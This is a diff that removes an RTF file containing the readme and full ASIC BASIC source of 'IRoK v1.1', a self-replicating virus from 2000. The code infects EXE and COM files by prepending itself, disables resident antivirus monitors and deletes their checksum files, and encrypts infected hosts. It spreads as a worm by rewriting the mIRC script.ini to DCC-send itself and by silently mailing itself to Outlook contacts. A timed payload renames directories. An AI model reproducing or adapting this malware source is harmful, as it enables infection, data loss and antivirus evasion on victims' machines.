@@ -1,1025 +1,1006 @@
-{\rtf1\ansi\deff0\deftab720{\fonttbl{\f0\fswiss MS Sans Serif;}{\f1\froman\fcharset2 Symbol;}{\f2\fmodern\fprq1\fcharset238 Courier New;}{\f3\fnil Courier Neu;}}
-{\colortbl\red0\green0\blue0;\red192\green192\blue192;\red128\green128\blue128;}
-\deflang1031\pard\plain\f2\fs16\cf1 =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
-\par 
-\par As this *is* a replicating virus, it is recommended you use extreme caution
-\par when dealing with it. The author frowns upon intentional misuse of this
-\par virus as it was written for *educational* purposes only! Any other use is
-\par prohibited!
-\par 
-\par Warning: This virus does contain some code which can result in data loss
-\par when triggered. It is not advised to play around with this virus.
-\par 
-\par Virus Author.: Raid - [SLAM] February-March 2000
-\par Virus Name  .: IRoK v1.1
-\par Virus Target.: EXE and COM infection.
-\par Virus Size...: 10,000 bytes in length.
-\par Target OS....: DOS - Win3x - Win9x - WinNT - Os2Warp*
-\par                W2k based operating systems have not been tested for
-\par                compatability. This virus may or may not function
-\par                on those operating systems.
-\par Encryption...: Yes - AntiAv v1.03
-\par Payload......: Yes. Time triggered. May cause data loss when triggered.
-\par AntiAV.......: Yes. Vsafe/Vshield & Norton v4/v5 resident blocker disable.
-\par Stealth......: Yes. The infected executable will not be aware of the virus.
-\par Sleep........: Yes. Between 3pm to 5pm*
-\par Worm Ability.: Yes. OutLook And Mirc supported. Irok takes advantage of
-\par                the windows scripting host to handle most of the outlook
-\par                support. Implementing this turned out to be too easy. ;p
-\par 
-\par 
-\par As this *is* a replicating virus, it is recommended you use extreme caution
-\par when dealing with it. The author frowns upon intentional misuse of this
-\par virus as it was written for *educational* purposes only! Any other use is 
-\par prohibited!
-\par 
-\par 
-\par Please view the file included with this archive named 'Warning.you' for
-\par more information regarding an anti-viral product you'd be better off avoid-
-\par ing.
-\par 
-\par DISCLAIMER:
-\par THE AUTHOR ASSUMES NO LIABILITY WHATSOEVER FOR ANY USE AND/OR MISUSE
-\par RESULTING FROM THIS DOCUMENTATION AND/OR ANY BINARIES INCLUDED.
-\par 
-\par IRoK's engine has a 'Safe Infect' feature. Which means, until a file has
-\par become infected, IRoK's payloads are off, and it is restricted to current
-\par directory only. Only when IRoK is executed from an infected file are
-\par the payloads and other spreading systems online. This allows you to safely
-\par study IRoK, infecting executables without any risk to yourself. Of course,
-\par this feature was only added for EDUCATIONAL PURPOSES! The author is not
-\par suggesting in any way shape or form, nor was this routine written to break
-\par any laws or suggest to do so in any way shape or form.
-\par 
-\par This virus does employ worm support if the infected user makes use of the
-\par mIRC client and has it installed in the default directory.  If these
-\par conditions are met, IRoK will create a new script.ini file (overwriting any
-\par previous ones the user may already have) with instructions to initiate a
-\par DCC send with anyone who joins a channel the infected user is in. After
-\par writing a new script.ini file, irok will create an executable of itself
-\par named irok.exe which is used by the script for dcc sending the virus as
-\par a worm. The executable created is modified to engage screen saving when
-\par launched, So as to hide it's infectious intentions from the user.
-\par 
-\par Irok will also attempt to send a message to 65 users listed in the
-\par infected users addressbook if they are an OutLook user. This letter tells
-\par them that Irok is a screen saver taken from paramount pictures website.
-\par The infected user will not be aware of the fact that he is sending out
-\par emails to some of his/her friends and business contacts. The vbs file
-\par responsible for this is only created once by irok, and does self destruct
-\par leaving no evidence behind.
-\par 
-\par To make disinfection difficult and annoying, This virus employs
-\par AntiAVFuCK (tm) encryption (c) 1998 [Raid slam]. This encryption
-\par technique does pose a risk to your executables. Infected executables
-\par must be handled with caution and properly to prevent date/time stamp
-\par changes, which WILL result in corruption of the file when it is later
-\par executed.
-\par 
-\par The Outlook support present in this version of Irok is due mostly because
-\par of a generous virus author by the name of Jackie from Metaphase. He allowed
-\par me to borrow the modified section of code that irok uses for outlook
-\par communication. Thanks once again Jackie!
-\par 
-\par This virus will take advantage of an SVGA card if the user has one present
-\par in his/her system. The effect is similiar to a first person side view
-\par of something (you) flying in space. Depending on your system speed, the
-\par image might fly by too fast to view it, lucky you. Pressing enter while
-\par the screen saver is running will exit it.
-\par 
-\par IRoK does have built in working sleep routines. However in response to a
-\par certain person who shall remain nameless, They do have the ability to bring
-\par the entire virus back online on a moments Notice. Do you feel like some
-\par russian roulette tonight?
-\par 
-\par This is the second binary release of v1.1 IRoK. Previous binary release is
-\par identified by Mcafee 4.x using march dat files as a possible Toadie Varient
-\par This is due to the compression/encryption program in use on those viruses.
-\par Because previous versions of IRoK also used this encryption routine, they
-\par will be detected as a possible Toadie. IRoK and Toadie are *not* the same
-\par virus!  This binary release although slightly larger in size, corrects
-\par this issue regarding mcafee. -Burned once twice shy, fuckers.
-\par 
-\par Various lyrics used in the IRoK virus are from assorted Tool and Nirvana
-\par songs which I felt were appropriate for this virus design.
-\par 
-\par Finally, IRoK does employ some routines which might cause data loss when
-\par and if they should trigger. You may wish to consider backing up your system
-\par before experimenting with this virus. Should something go wrong, you could
-\par wind up losing everything.
-\par 
-\par 
-\par rem [IRoK] version 1.1
-\par rem A creation of Raid [SLAM] (co 420 productions)
-\par rem  This virus was written using Asic v5 by 80/20 software and Tasm
-\par rem v3.01 by Borland Software. Instructions for compilation not
-\par rem provided. Disclaimer: Use at your own risk, I claim no responsibility.
-\par rem Goodies:
-\par rem \'fe Exe/com infection by prepending.
-\par rem \'fe AntiAvfuck(tm) encryption on infected executables.
-\par rem \'fe AntiAV: Vsafe/Vshield, Norton Resident blocker Disable
-\par rem \'fe The virus will sleep between 3pm- 5pm, Only host operation, No infect
-\par rem \'fe If it's 21 minutes at the hour; IROK will say hello
-\par rem \'fe Cross-OS compatable. Dos/Win/os2 exe/coms can be infected!
-\par rem \'fe Travels via IRC using mIRC client [irok.exe]
-\par rem \'fe IRoK may decide to fuck with the infected user. if current
-\par rem   time is equal to 17 minutes, Irok might rename all directory
-\par rem   entries from root on the current drive to high ascii characters.
-\par rem   This causes much hassle for NTFS file systems.
-\par rem \'fe Irok can also travel as a worm via Microsoft Outlook programs.
-\par rem   if the user has this program installed, Irok will attempt to spread
-\par rem   by creating an irokrun.vbs file which will tell outlook to send
-\par rem   a letter (created by the vbs file) and irok.exe as an attachment. the
-\par rem   letter invites the user into running the file. The sending computer
-\par rem   user is not informed at any time he/she is sending any email. The
-\par rem   addresses are taken (65) from his/her address book. Once a send
-\par rem   of the emails has been completed, all traces of it are erased from
-\par rem   the sending machine. The vbs file will self delete once it has finished
-\par rem   running, leaving no trace of it on the host machine.
-\par rem Allocate memory for the virus binary and encryption buffer.
-\par rem Size is set as virus binary/2
-\par dim virus_data(5000)
-\par dim host_data(5000)
-\par 
-\par rem Where do we live? Enable the critical error handler
-\par drive$=getdrive()
-\par drive$=drive$+"\\"
-\par crlf$="__"
-\par call sub"Criterror!"
-\par randomize
-\par sleepy=0
-\par virus_size=10000
-\par virus_size&=virus_size
-\par infect_target$="*.exe|*.com|"
-\par vsafe_stats=0
-\par gosub vsafe_toggle:
-\par vsafe_stats=cx
-\par call sub "exename" hostname$
-\par oldhostname$=hostname$
-\par rem Get current minute/hour of current time.
-\par a$=time$
-\par hre$=left$(a$,2)
-\par min$=mid$(a$,4,2)
-\par if hre$>"14" then
-\par if hre$<"18" then
-\par sleepy=1
-\par rem one in ten chance of ignoring sleep orders.
-\par range=10
-\par gosub rand_num:
-\par if a=8 then
-\par sleepy=0
-\par rem Sleep ignored, We run full
-\par endif
-\par 
-\par endif
-\par endif
-\par 
-\par rem Get our current directory. Since we will be changing directories later
-\par rem on in the code, We need to retain the name of the one we're in now.
-\par homedir$=getdir(0)
-\par a$=left$(homedir$,1)
-\par if a$<>"\\" then
-\par homedir$="\\"+homedir$
-\par endif
-\par 
-\par rem Clear out any AV checksum files and prepare to infect.
-\par gosub waste:
-\par filename$=hostname$
-\par hostsize&=filelen(filename$)
-\par getem=0
-\par gosub pre_open:
-\par gosub open_file:
-\par bytesize=virus_size
-\par dx=varptr(virus_data(0))
-\par gosub read_file:
-\par gosub close_file:
-\par getem=1
-\par gosub pre_open:
-\par 
-\par if hostsize&=virus_size& then
-\par rem We match our original size, Assume 1stgen execution. Current directory
-\par rem infect only. All payloads (including worms) are offline.
-\par rem just in case IRoK is asleep, we have to wake him up.
-\par sleepy=0
-\par print"\'fe IRoK v1.1 is initializing...";
-\par gosub cur_dir:
-\par print"Ok!"
-\par goto bye:
-\par endif
-\par 
-\par rem Screen saver comes on if were in dropper mode.
-\par tempsize&=virus_size&
-\par tempsize&=tempsize&+1&
-\par if hostsize&=tempsize& then
-\par rem IRoK might be sleeping, wake up him since were supposed
-\par rem to be infecting.
-\par sleepy=0
-\par clear_to_run=0
-\par rem it's Screen Saver time,
-\par scrsave=1
-\par endif
-\par 
-\par rem Infect files in current directory.
-\par gosub cur_dir:
-\par 
-\par Rem to save code space and time, We no longer count PATHS for infection
-\par rem nor do we randomly choose them. Instead, we will simply target and
-\par rem infect the first 20.
-\par rem attempt worm drop for mirc, and see about dropping the vbsmodule
-\par rem for outlook.
-\par gosub mirc_drop:
-\par gosub vbsdrop:
-\par for path_tally=0 to 20
-\par n=path_tally
-\par gosub path_infect:
-\par next path_tally
-\par 
-\par if scrsave=1 then
-\par call sub "Stars"
-\par rem We're in dropper mode - Stop here or crash crash we go later on!
-\par end
-\par endif
-\par 
-\par exit=0
-\par start=1
-\par while exit=0
-\par a$=environ$(start)
-\par a=instr(a$,"COMSPEC=")
-\par if a>0 then
-\par exit=1
-\par b=len(a$)
-\par b=b-8
-\par b$=right$(a$,b)
-\par a$=b$
-\par endif
-\par if a$="" then
-\par exit=1
-\par endif
-\par start=start+1
-\par wend
-\par comspec$=a$
-\par 
-\par rem We will now attempt to execute the host's original code.
-\par rem If we were unable to restore the host to it's previous state,
-\par rem we will not attempt to execute it.
-\par rem Payloads always have the option of triggering either before, or
-\par rem after the original file has executed.
-\par 
-\par gosub payload:
-\par if clear_to_run=1 then
-\par rem remove ourselves from the host, It's time to execute it.
-\par hostname$=oldhostname$
-\par filename$=hostname$
-\par gosub virus_disinfect:
-\par yourparm$=command$
-\par gosub run_exec:
-\par endif
-\par 
-\par rem Put ourselves back, run through payloads again.
-\par r=vsafe_stats
-\par vsafe_stats=0
-\par gosub vsafe_toggle:
-\par vsafe_stats=r
-\par filename$=hostname$
-\par 
-\par 
-\par rem Ensure another copy of this virus has not infected this file
-\par rem While it's been running. We do this by checking for the infection
-\par rem marker. If the infection marker is not found, We will install ourselves
-\par rem back into the host file via prepending infection.
-\par infected=0
-\par gosub prev_check:
-\par if infected=0 then
-\par gosub lets_infect:
-\par endif
-\par gosub payload:
-\par 
-\par 
-\par rem Search the current directory for possible exe/com files which have not
-\par rem been infected either because we reached our limit on the previous infect
-\par rem run, or because the file simply wasn't there or unavailable during our
-\par rem previous run.
-\par infected=0
-\par gosub cur_dir:
-\par 
-\par rem Change directories one at a time until we reach root. At each change, we
-\par rem will be looking for new currently not-infected exe/com files.
-\par infected=0
-\par exit1=0
-\par while exit1=0
-\par chdir".."
-\par if error>0 then
-\par exit1=1
-\par else
-\par gosub cur_dir:
-\par endif
-\par wend
-\par rem now return to home
-\par chdir homedir$
-\par gosub vsafe_toggle:
-\par 
-\par bye:
-\par rem End of virus reached.
-\par end
-\par 
-\par Lets_infect:
-\par rem Install our virus code via prepending.
-\par gosub hide_host:
-\par hostsize&=filelen(filename$)
-\par getem=0
-\par gosub pre_open:
-\par gosub open_file:
-\par gosub get_fdt:
-\par bytesize=virus_size
-\par dx=varptr(host_data(0))
-\par gosub read_file:
-\par move_way&=0&
-\par gosub move_file_pointer:
-\par bytesize=virus_size
-\par dx=varptr(virus_data(0))
-\par gosub write_file:
-\par move_way&=hostsize&
-\par gosub move_file_pointer:
-\par gosub cypher_host:
-\par dx=varptr(host_data(0))
-\par bytesize=virus_size
-\par gosub write_file:
-\par gosub set_fdt:
-\par kewl=kewl+1
-\par gosub close_file:
-\par getem=1
-\par gosub pre_open:
-\par gosub res_host:
-\par return
-\par 
-\par vsafe_toggle:
-\par ax=&hexfa02
-\par dx=&hex5945
-\par bx=vsafe_stats
-\par int86(&hex16,ax,bx,cx,dx,na,na,na,na,na)
-\par rem Now, just in case Norton v4/5 series resident DOS
-\par rem behavior monitor is running; Turn it off :)
-\par rem code is mov ax,0fe02h; mov si, 4e41h; mov di, 4e55; int 2fh
-\par rem equ machine code is below (See, I can code a little in asm too :p)
-\par code &hexb8,&hex02,&hexfe,&hexbe,&hex41,&hex4e,&hexbf,&hex55,&hex4e,&hexcd,&hex2f
-\par return
-\par 
-\par cypher_host:
-\par rem changed it a little again. Fuck you frisk.
-\par y=varptr(host_data(0))
-\par z=y+virus_size
-\par e=varptr(virus_data(0))
-\par key=newdate
-\par r=e
-\par for x=y to z
-\par a=peek(x)
-\par b=peek(r)
-\par ax=a
-\par bx=key
-\par gosub cpu_xor:
-\par bx=b
-\par gosub cpu_xor:
-\par poke x,ax
-\par key=key-virus_size
-\par ax=key
-\par bx=newtime
-\par gosub cpu_xor:
-\par key=bx
-\par r=r+1
-\par next x
-\par return
-\par 
-\par infect_check:
-\par rem routine checks for files to avoid, size validation and to make
-\par rem sure the file is not already infected. If any of the routines
-\par rem return infected=1 then the rest of the file  i/o does not
-\par rem occur (saves a few miliseconds i/o time)
-\par infected=0
-\par gosub do_not_touch:
-\par if infected=0 then
-\par gosub size_check:
-\par endif
-\par if infected=0 then
-\par gosub prev_check:
-\par endif
-\par return
-\par 
-\par prev_check:
-\par rem Is this file already infected?
-\par getem=0
-\par gosub pre_open:
-\par sig$="    "
-\par gosub open_file:
-\par move_way&=28
-\par gosub move_file_pointer:
-\par dx=varptr(sig$)
-\par bytesize=4
-\par gosub read_file:
-\par gosub close_file:
-\par getem=1
-\par gosub pre_open:
-\par if sig$="1234" then
-\par infected=1
-\par endif
-\par if file_handle<5 then
-\par rem We couldn't open the damn file to check, assume it is indeed
-\par rem infected. and let's not fool with it. :)
-\par infected=1
-\par endif
-\par return
-\par 
-\par 
-\par do_not_touch:
-\par rem Make sure the following files are NOT infected or
-\par rem otherwise tampered with.  This routine actually
-\par rem seperates the filename from its path and extension
-\par rem then proceeds to compare it. Make sure pattern matching
-\par rem is OFF by default (match=0)
-\par match=0
-\par a$=filename$
-\par b=len(a$)
-\par b=b-4
-\par b$=left$(a$,b)
-\par b=len(b$)
-\par d=varptr(b$)
-\par c=d+b
-\par e=-1
-\par exit=0
-\par while exit=0
-\par a=peek(c)
-\par e$=chr$(a)
-\par if e$="\\" then
-\par exit=1
-\par else
-\par e=e+1
-\par c=c-1
-\par endif
-\par wend
-\par file_name$=right$(b$,e)
-\par file_name$=ucase$(file_name$)
-\par rem Now enable pattern matching and avoid any files
-\par rem with the characters below in there names.
-\par match=1
-\par nt$="win|dll|spa|man|drv|scr|krnl|386|msc|com|exp|mou|gw|go|sta|use|gdi|con|"
-\par gosub check_them1:
-\par nt$="set|tas|"
-\par gosub check_them1:
-\par return
-\par 
-\par size_check:
-\par rem make sure the target file is larger then our virus
-\par rem if it's not, we must not bother to infect it.
-\par a&=filelen(filename$)
-\par if a&<virus_size& then
-\par rem file is  too small
-\par infected=1
-\par endif
-\par return
-\par 
-\par cur_dir:
-\par rem routine searches for and infects files in current directory
-\par rem this routine is used 2 times, so I just decided to make it a
-\par rem subroutine to save bytes.
-\par virupath$=""
-\par gosub start_virus:
-\par return
-\par 
-\par waste:
-\par rem routine samples various checksum files and deletes them
-\par ab$=filename$
-\par ns$="anti-vir.dat|chklist.ms|chklist.cps|vs.vsn|ivb.ntz|"
-\par gosub waste_file:
-\par filename$=ab$
-\par return
-\par 
-\par 
-\par waste_file:
-\par filename$=""
-\par a=len(ns$)
-\par for x=1 to a
-\par b$=mid$(ns$,x,1)
-\par if b$="|" then
-\par filename$=virupath$+filename$
-\par newattr=0
-\par gosub set_attr:
-\par kill filename$
-\par filename$=""
-\par else
-\par filename$=filename$+b$
-\par endif
-\par next x
-\par return
-\par 
-\par rand_num:
-\par rem gets us a random number, of the selected range
-\par rem settable with the 'range' value. Saves bytes by only
-\par rem coding this part once and calling it on occasion for various
-\par rem things.
-\par a=rnd(0)
-\par a=a mod range
-\par if target=0 then
-\par a=a+1
-\par endif
-\par return
-\par 
-\par path_infect:
-\par rem routine proceeds to infect selected path given via the 'n' variable
-\par rem Notice, another safety check. This routine will abort if the
-\par rem selected path does not exist.
-\par           call sub "path", n, virupath$
-\par           i=LEN(virupath$)
-\par           if i>0 then
-\par           b$=right$(virupath$,1)
-\par         if b$<>"\\" then
-\par         virupath$=virupath$+"\\"
-\par         endif
-\par         rem Before we infect, trash checksum files
-\par 
-\par         gosub waste:
-\par         gosub start_virus:
-\par endif
-\par return
-\par 
-\par hide_host:
-\par rem host_hide module
-\par oldname$=filename$
-\par b=varptr(filename$)
-\par c=len(filename$)
-\par d=b+c
-\par b=d-3
-\par d=d-1
-\par range=36
-\par for x=b to d
-\par gosub rand_num:
-\par e=a
-\par e=e+140
-\par poke x,e
-\par next x
-\par rem Now the filename has been changed, Lets rename it real quick :)
-\par gosub waste:
-\par name oldname$ as filename$
-\par return
-\par 
-\par res_host:
-\par gosub waste:
-\par name filename$ as oldname$
-\par return
-\par 
-\par cpu_xor:
-\par rem Shrug, asic has no built in XOR routine, so we
-\par rem chat with the CPU ourselves to XOR it :)
-\par SETREGS (AX,BX,NA,NA,NA,NA,NA,NA,NA)
-\par CODE &HEX31, &HEXD8
-\par GETREGS (AX,NA,NA,NA,NA,NA,NA,NA,NA)
-\par rem ENd of cpu-xor chat
-\par return
-\par 
-\par check_them:
-\par rem this routine does comparison, so that we do NOT attack the wrong
-\par rem files which may result in a system lockup. Shrug
-\par rem this routine also does match comparisons if match=1.
-\par nt$=ucase$(nt$)
-\par if match=0 then
-\par b=instr(nt$,file_name$)
-\par else
-\par b=instr(file_name$,nt$)
-\par endif
-\par if b>0 then
-\par infected=1
-\par endif
-\par return
-\par 
-\par check_them1:
-\par ns$=nt$
-\par nt$=""
-\par a=len(ns$)
-\par for x=1 to a
-\par b$=mid$(ns$,x,1)
-\par if b$="|" then
-\par gosub check_them:
-\par nt$=""
-\par else
-\par nt$=nt$+b$
-\par endif
-\par next x
-\par nt$=ns$
-\par return
-\par 
-\par 
-\par 
-\par 
-\par start_virus:
-\par rem Despite this routines name, it's not actually the start of the virus.
-\par rem But it does setup what we're looking for. :-)
-\par proc$=""
-\par length_infect=len(infect_target$)
-\par for exe_com=1 to length_infect
-\par b$=mid$(infect_target$,exe_com,1)
-\par if b$="|" then
-\par proc$=virupath$+proc$
-\par gosub actual_virus_replication_start:
-\par proc$=""
-\par else
-\par proc$=proc$+b$
-\par endif
-\par next exe_com
-\par return
-\par 
-\par rem Interrupt Driven file i/o for create/open/read/write and move file
-\par rem pointer code. This is the 'transmission' of this virus engine.
-\par 
-\par rem ***Move file pointer.
-\par 
-\par move_file_pointer:
-\par rem Moves file pointer from start of file to whereever I wanna go
-\par rem Routine called is patched(hacked) from asilib.lib
-\par method=0
-\par call sub "fseek" file_handle, move_way&, method, errcode
-\par return
-\par 
-\par virus_disinfect:
-\par rem Remove our viral code from the host, and restore to the host's previous
-\par rem state. Use name extension masking. [This evades most dos/win mem-res
-\par rem behavior blockers] Host is named in filename$ setting before call is
-\par rem made to this routine. Important! You must have a copy of the virus body
-\par rem previous loaded into the arrays *before* calling this routine. Failure
-\par rem to do so will certainly result in corruption of file contents.
-\par target=0
-\par gosub hide_host:
-\par hostsize&=filelen(filename$)
-\par getem=0
-\par gosub pre_open:
-\par gosub open_file:
-\par gosub get_fdt:
-\par hosttemp&=hostsize&-virus_size&
-\par move_way&=hosttemp&
-\par gosub move_file_pointer:
-\par bytesize=virus_size
-\par dx=varptr(host_data(0))
-\par gosub read_file:
-\par move_way&=0&
-\par gosub move_file_pointer:
-\par gosub cypher_host:
-\par dx=varptr(host_data(0))
-\par bytesize=virus_size
-\par gosub write_file:
-\par if byteswritten=virus_size then
-\par clear_to_run=1
-\par endif
-\par gosub set_fdt:
-\par gosub close_file:
-\par gosub strip_garbage:
-\par getem=1
-\par gosub pre_open:
-\par gosub res_host:
-\par return
-\par 
-\par rem ***Strip appended encrypted host data from disinfected host.
-\par 
-\par strip_garbage:
-\par rem This routine quickly scrapes off the appended data
-\par rem we wrote during the infection process
-\par gosub open_file:
-\par move_way&=hosttemp&
-\par gosub move_file_pointer:
-\par dx=0
-\par bytesize=0
-\par gosub write_file:
-\par gosub set_fdt:
-\par gosub close_file:
-\par return
-\par 
-\par rem ***Attribute get/set interrupts
-\par 
-\par get_attr:
-\par AX = &HEX4300
-\par DX = VARPTR(Filename$)
-\par CX = NewAttr
-\par INT86(&HEX21,AX,NA,CX,DX,NA,NA,NA,NA,NA)
-\par return
-\par 
-\par set_attr:
-\par AX = &HEX4301
-\par DX = VARPTR(Filename$)
-\par CX = NewAttr
-\par INT86(&HEX21,AX,NA,CX,DX,NA,NA,NA,NA,NA)
-\par return
-\par 
-\par pre_open:
-\par rem *** routine when called with getem=0 will
-\par rem obtain the current file attributes, retain this
-\par rem and reset the attribute to null for read/write.
-\par rem If called with getem=1 it will restore the attribute
-\par rem to what it was previously.
-\par if getem=0 then
-\par gosub get_attr:
-\par oldattr=newattr
-\par newattr=0
-\par gosub set_attr:
-\par else
-\par newattr=oldattr
-\par gosub set_attr:
-\par endif
-\par return
-\par 
-\par 
-\par rem ***Get/Set Date/Time stamps
-\par 
-\par get_fdt:
-\par if file_handle>4 then
-\par AX=&HEX5700
-\par BX=FILE_HANDLE
-\par INT86(&HEX21,AX,BX,CX,DX,NA,NA,NA,NA,NA)
-\par NEWDATE=CX
-\par NEWTIME=DX
-\par endif
-\par RETURN
-\par 
-\par set_fdt:
-\par if file_handle>4 then
-\par AX=&HEX5701
-\par BX=FILE_HANDLE
-\par CX=NEWDATE
-\par DX=NEWTIME
-\par INT86(&HEX21,AX,BX,CX,DX,NA,NA,NA,NA,NA)
-\par endif
-\par RETURN
-\par 
-\par rem ***Create/Open/Read/Write/Close
-\par 
-\par create_file:
-\par REM Create filename specified in filename$, with normal attribute.
-\par ax=&hex3c00
-\par cx=0
-\par dx=varptr(filename$)
-\par int86(&hex21,ax,na,cx,dx,na,na,na,na,na)
-\par file_handle=ax
-\par return
-\par 
-\par 
-\par rem open_file chart!
-\par rem ax=&hex3d00
-\par rem read-only
-\par rem ax=&hex3d01
-\par rem write only
-\par rem ax=&hex3d02
-\par rem read/write
-\par 
-\par open_file:
-\par rem See chart for access mode used.
-\par AX=&HEX3D02
-\par DX = VARPTR(Filename$)
-\par INT86(&HEX21,AX,NA,na,DX,NA,NA,NA,NA,NA)
-\par file_handle=ax
-\par return
-\par 
-\par write_file:
-\par rem this routine will write selected bytes at whatever current position
-\par rem from whatever buffer i choose into the file.
-\par rem if the routine did not write all data ax will not equal cx upon
-\par rem return from int call.
-\par rem define dx register before calling this routine to point to the
-\par rem memory address of the buffer area you want to write from. like so:
-\par rem dx=varptr(buffer(0))
-\par rem cx is how many bytes to write :)
-\par if file_handle>4 then
-\par ax=&hex4000
-\par bx=file_handle
-\par cx=bytesize
-\par int86(&hex21,ax,bx,cx,dx,na,na,na,na,na)
-\par byteswritten=ax
-\par endif
-\par return
-\par 
-\par read_file:
-\par rem as the name implies, it reads bytes into a buffer. :-)
-\par rem as with write_file, you need to predefine the dx register for the
-\par rem buffer where you want the info stored. Like so: dx=varptr(buffer(0))
-\par rem if you don't, this routine will not work, or will overwrite some
-\par rem other section of memory. And for virus coding, this is very bad! :)
-\par rem cx register is how many bytes to read :)
-\par if file_handle>4 then
-\par ax=&hex3f00
-\par bx=file_handle
-\par cx=bytesize
-\par int86(&hex21,ax,bx,cx,dx,na,na,na,na,na)
-\par bytesread=ax
-\par endif
-\par return
-\par 
-\par close_file:
-\par rem Close the file handle. If the file handle is less then 4, then
-\par rem this routine will simply exit.
-\par if file_handle>4 then
-\par ax=&hex3e00
-\par bx=file_handle
-\par int86(&hex21,ax,bx,na,na,na,na,na,na,na)
-\par endif
-\par return
-\par 
-\par actual_virus_replication_start:
-\par rem Did I mention this is a runtime virus? We actually have to look
-\par rem for our prey.
-\par errcode=0
-\par attr=6
-\par kewl=0
-\par virii=7
-\par        CALL SUB "FindFirstF" proc$ Attr ErrCode
-\par        WHILE ErrCode = 0
-\par           CALL SUB "GetNameF" FileName$
-\par   filename$=virupath$+filename$
-\par   if sleepy=0 then
-\par   gosub infect_check:
-\par if infected=0 then
-\par gosub lets_infect:
-\par endif
-\par else
-\par errcode=1
-\par endif
-\par          CALL SUB "FindNextF" ErrCode
-\par          if kewl=virii then
-\par          errcode=1
-\par          endif
-\par    WEND
-\par return
-\par 
-\par run_exec:
-\par rem prepares conventional calling.
-\par yourparm$=ltrim$(yourparm$)
-\par yourparm$=rtrim$(yourparm$)
-\par passvalue$="/c "+hostname$
-\par if yourparm$<>"" then
-\par passvalue$=passvalue$+" "
-\par passvalue$=passvalue$+yourparm$
-\par endif
-\par N = LEN(passvalue$)
-\par A$ = CHR$(N)
-\par A$ = A$ + passvalue$
-\par B$ = CHR$(13)
-\par A$ = A$ + B$
-\par passvalue$=a$
-\par call comspec$,passvalue$
-\par return
-\par 
-\par 
-\par 
-\par dump_msg:
-\par length_of_msghdr=len(msg$)
-\par for writemsgs=1 to length_of_msghdr
-\par b$=mid$(msg$,writemsgs,1)
-\par if b$="|" then
-\par rem Dump section. We're using ASIC file IO for this, Quick and dirty.
-\par rem Adds a few more bytes to our size I'm sure, But we're HLL, this
-\par rem happens.
-\par print #2,tempvar$ NONULL
-\par print #2,crlf$ NONULL
-\par tempvar$=""
-\par else
-\par tempvar$=tempvar$+b$
-\par endif
-\par next writemsgs
-\par return
-\par 
-\par rem ***BEGIN PAYLOAD(S) CODE
-\par payload:
-\par clear_to_run=1
-\par if hre$>"20" then
-\par rem Executables remain offline for the remainder of the evening.
-\par clear_to_run=0
-\par endif
-\par 
-\par 
-\par if min$="17" then
-\par rem We're fixing to hose this dudes drive. Well, not really.
-\par rem We're renaming all files/directorys from current\\root to
-\par rem high ascii characters. The user doesn't actually lose anything,
-\par rem he just (average user) doesn't know what to do at this point. ;p
-\par rem this takes a second or two, so We're going to display some
-\par rem text to keep the user busy.
-\par cls
-\par print"Some say the end is near. Some say we'll see Armageddon"
-\par print"soon. I certainly hope we will. The only way to fix it is"
-\par print"to flush it all away. Any fucking joint, any fuckin Day."
-\par print""
-\par print"Fuck all these gun toting hip gangster wannabes. Fuck your"
-\par print"tattoes, fuck all you junkies and your short memory. I'm"
-\par print"praying for rain, I'm prayin for tidal waves. I wanna see"
-\par print"the ground give way. I wanna watch it all go down. Mah"
-\par print"please flush it all away, I wanna see it go riding down. I"
-\par print"wanna see it go riding. Watch you flush it all away."
-\par print""
-\par print"Where do bad folks go when they die? They don't goto heaven"
-\par print"where the angels fly. They goto a lake of fire and fry. See"
-\par print"em again till the 4th of July. People cry and people moan."
-\par print"look for a dry place to call their own, look for a dry place"
-\par print"to rest there bones."
-\par print""
-\par gosub whack_a_system:
-\par print"Thanks for reading the text above, I've had enough time to"
-\par print"remove the contents of your hard disk for you. :-)"
-\par gosub keypress:
-\par endif
-\par 
-\par if min$="21" then
-\par print"\'fe IRoK v1.1 - RaiD/SLAM[2000]"
-\par gosub keypress:
-\par call sub "Stars"
-\par return
-\par endif
-\par 
-\par rem End of payload jumpsystem!
-\par 
-\par mirc_drop:
-\par filename$=drive$
-\par filename$=filename$+"mirc\\irok.exe"
-\par script$=drive$
-\par script$=script$+"mirc\\script.ini"
-\par gosub raidyworm:
-\par rem Worm copy dumped
-\par rem raidyworm returns filename$ that you sent.
-\par 
-\par tempfile$=filename$
-\par filename$=script$
-\par gosub set_attr:
-\par filename$=tempfile$
-\par rem drop script
-\par open"o",2,script$
-\par sensitivemsg=1
-\par msg$="[script]|n0=on 1:JOIN:#:\{|n1=if ($nick != $me) \{|"
-\par gosub dump_msg:
-\par msg$="n2=    /dcc send $nick "
-\par msg$=msg$+filename$
-\par msg$=msg$+"|"
-\par gosub dump_msg:
-\par msg$="n3=  \}|n4=\}|n5=on 1:TEXT:irok:#:/amsg My computer is 0wned by IRoK v1.1|"
-\par gosub dump_msg:
-\par close 2
-\par return
-\par 
-\par vbsdrop:
-\par rem we have to drop a piece of VBS material. We have an external routine
-\par rem which handles this. We need only create the worm file, and then
-\par rem call the routine. However, before we do this, We check to see if we've
-\par rem done this before. If so, we don't ever do it again. Well, unless the
-\par rem user deletes our marker.
-\par vbsdrop=0
-\par open"i",2,"c:\\windows\\system\\winrde.dll"
-\par if error>0 then
-\par rem we haven't done this, ok kewl.
-\par vbsdrop=1
-\par endif
-\par close 2
-\par if vbsdrop=1 then
-\par tempname$=filename$
-\par filename$="c:\\windows\\system\\irok.exe"
-\par gosub raidyworm:
-\par rem Ok, worms dropped.
-\par filename$=tempname$
-\par call sub "vbsroutine"
-\par rem Now create marker.
-\par open"o",2,"c:\\windows\\system\\winrde.dll"
-\par for x=1 to 8095
-\par print #2,x
-\par next x
-\par close 2
-\par endif
-\par return
-\par 
-\par whack_a_system:
-\par rem Simple routine. One line. ;p
-\par call sub "drago"
-\par return
-\par 
-\par 
-\par keypress:
-\par doh=0
-\par print""
-\par print"  Hey You!  <----------- >>> Push enter stupid!"
-\par while doh=0
-\par a$=inkey$
-\par if a$<>"" then
-\par doh=1
-\par endif
-\par wend
-\par return
-\par 
-\par raidyworm:
-\par rem worm dump
-\par rem specify filename to dump too in filename$
-\par newattr=0
-\par gosub set_attr:
-\par gosub create_file:
-\par tempsize=virus_size
-\par tempsize=tempsize+1
-\par bytesize=tempsize
-\par dx=varptr(virus_data(0))
-\par gosub write_file:
-\par gosub close_file:
-\par rem One worm to order.
-\par return
-\par 
